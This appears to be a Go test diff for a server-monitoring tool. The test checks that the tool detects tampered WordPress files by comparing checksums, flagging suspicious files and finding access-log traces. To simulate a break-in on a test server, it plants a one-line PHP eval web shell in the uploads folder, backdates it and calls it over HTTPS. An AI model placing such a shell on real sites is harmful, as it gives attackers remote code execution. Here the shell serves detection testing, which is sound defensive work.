@@ -2,8 +2,10 @@ package server_test
 
 import (
 	"context"
+	"crypto/tls"
 	"encoding/json"
 	"fmt"
+	"net"
 	"net/http"
 	"net/http/httptest"
 	"os"
@@ -29,23 +31,36 @@ func TestRealWebsites(t *testing.T) {
 		return strings.TrimSpace(string(out))
 	}
 	f := newField(t)
-	f.real = true
+	f.real, f.plugins = true, 30*time.Second
 	patience = 2 * time.Minute
 	defer func() { patience = 15 * time.Second }()
 	if os.Getenv("SI_ONLINE") != "" {
 		real := versions.New(nil)
-		f.e.versions.EndOfLife, f.e.versions.WordPress = real.EndOfLife, real.WordPress
+		f.e.versions.EndOfLife, f.e.versions.WordPress, f.e.versions.Downloads = real.EndOfLife, real.WordPress, real.Downloads
 	} else { // the untouched files of the first server stand in for wordpress.org
 		sums := map[string]string{}
 		for l := range strings.Lines(says(names[0], "cd /srv/www/wordpress && find . -type f -exec md5sum {} +")) {
 			sum, file, _ := strings.Cut(strings.TrimSpace(l), "  ./")
 			sums[file] = sum
 		}
-		srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+		plugin := map[string]map[string]string{}
+		for l := range strings.Lines(says(names[0], "cd /srv/www/wordpress/wp-content/plugins/akismet && find . -type f -exec sha256sum {} +")) {
+			sum, file, _ := strings.Cut(strings.TrimSpace(l), "  ./")
+			plugin[file] = map[string]string{"sha256": sum}
+		}
+		srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+			if strings.HasPrefix(r.URL.Path, "/plugin-checksums/") {
+				if !strings.HasPrefix(r.URL.Path, "/plugin-checksums/akismet/") {
+					w.WriteHeader(http.StatusNotFound)
+					return
+				}
+				_ = json.NewEncoder(w).Encode(map[string]any{"files": plugin})
+				return
+			}
 			_ = json.NewEncoder(w).Encode(map[string]any{"checksums": sums})
 		}))
 		defer srv.Close()
-		f.e.versions.WordPress = srv.URL
+		f.e.versions.WordPress, f.e.versions.Downloads = srv.URL, srv.URL
 	}
 	ctx, stop := context.WithCancel(t.Context())
 	defer stop()
@@ -159,6 +174,33 @@ func TestRealWebsites(t *testing.T) {
 				t.Errorf("applications: %v", seen)
 			}
 
+			// nothing in an untouched WordPress is suspicious
+			for _, n := range []string{"shop.example.com", "static.example.com/blog"} {
+				d := f.a.suspects(sites[n].ID)
+				if len(d.List) != 0 || d.Folder == nil {
+					t.Errorf("%s: %+v", n, d)
+				}
+			}
+			var clean inventory.SiteDetail
+			f.a.must("GET", fmt.Sprintf("/sites/%d", sites["shop.example.com"].ID), nil, &clean, 200)
+			if len(clean.Extensions) == 0 || clean.Extensions[0].Name == "" || !strings.Contains(fmt.Sprint(clean.Extensions), " akismet ok ") {
+				t.Errorf("the plugin is not as published: %v", clean.Extensions)
+			}
+
+			// somebody breaks in: a program among the pictures, code in a plugin; then calls it
+			says(name, "cd /srv/www/wordpress/wp-content && mkdir -p uploads/2026 && echo '<?php @eval($_POST[1]);' > uploads/2026/x.php && echo '// x' >> plugins/akismet/class.akismet.php && touch -d 2020-01-01 uploads/2026/x.php")
+			web := http.Client{Timeout: 10 * time.Second, Transport: &http.Transport{TLSClientConfig: &tls.Config{InsecureSkipVerify: true, ServerName: "shop.example.com"}}} // #nosec G402 -- a server of this test with a certificate of its own
+			call, err := http.NewRequestWithContext(t.Context(), http.MethodGet, "https://"+net.JoinHostPort(address, "443")+"/wp-content/uploads/2026/x.php?secret=1", nil)
+			if err != nil {
+				t.Fatal(err)
+			}
+			call.Host = "shop.example.com"
+			answer, err := web.Do(call)
+			if err != nil {
+				t.Fatal(err)
+			}
+			_ = answer.Body.Close()
+
 			// somebody changes a file of WordPress, adds one and removes one
 			says(name, "cd /srv/www/wordpress && echo '// x' >> wp-login.php && echo '<?php' > wp-includes/evil.php && rm wp-admin/about.php")
 			sites = check(root.ID)
@@ -174,6 +216,20 @@ func TestRealWebsites(t *testing.T) {
 				t.Errorf("extensions: %v", one.Extensions)
 			}
 			t.Logf("extensions: %v", one.Extensions)
+			bad := map[string]string{}
+			for _, s := range f.a.suspects(one.ID).List {
+				bad[s.File] = strings.Join(s.Reasons, " ")
+				t.Logf("suspicious: %s %v, placed %v, near %d, traces %s", s.File, s.Reasons, s.Placed, s.Near, traced(s))
+				if len(s.Sum) != 64 || s.Placed == nil || time.Since(*s.Placed) > time.Hour || s.Near == 0 {
+					t.Errorf("not all is known: %+v", s)
+				}
+				if s.File == "wp-content/uploads/2026/x.php" && (s.Written.Year() > 2020 || !strings.Contains(traced(s), " GET /wp-content/uploads/2026/x.php") || strings.Contains(traced(s), "secret")) {
+					t.Errorf("traces: %s, written %v", traced(s), s.Written)
+				}
+			}
+			if len(bad) != 4 || bad["wp-content/uploads/2026/x.php"] != "remote uploads" || bad["wp-content/plugins/akismet/class.akismet.php"] != "plugin_changed" || bad["wp-includes/evil.php"] != "core_extra" || bad["wp-login.php"] != "core_changed" {
+				t.Errorf("suspicious: %v", bad)
+			}
 			f.e.judge()
 			levels := map[string]int{}
 			var list warn.Page
@@ -181,7 +237,7 @@ func TestRealWebsites(t *testing.T) {
 			for _, w := range list.Warnings {
 				levels[w.Rule] = w.Level
 			}
-			if levels["wordpress"] != 3 || levels["certificate"] != 1 {
+			if levels["wordpress"] != 3 || levels["wordpress_files"] != 2 || levels["certificate"] != 1 {
 				t.Errorf("warnings: %v", levels)
 			}
 		})
